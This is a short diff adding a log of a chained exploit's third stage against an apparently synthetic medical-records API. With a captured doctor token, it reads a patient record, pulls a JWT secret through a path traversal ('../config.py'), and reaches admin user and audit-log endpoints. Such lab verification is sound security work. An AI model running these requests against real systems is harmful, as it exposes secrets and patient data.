@@ -1,0 +1,5 @@
+Chained exploit Stage 3 API verification (captured doctor_a token value omitted).
+GET /api/records/1 => HTTP 200; patient_id=4; internal_notes present.
+GET /api/files/1?path=../config.py => HTTP 200; JWT secret present in returned synthetic app config.
+GET /api/admin/users => HTTP 200; users=6.
+GET /api/admin/audit-logs => HTTP 200; rows=33.
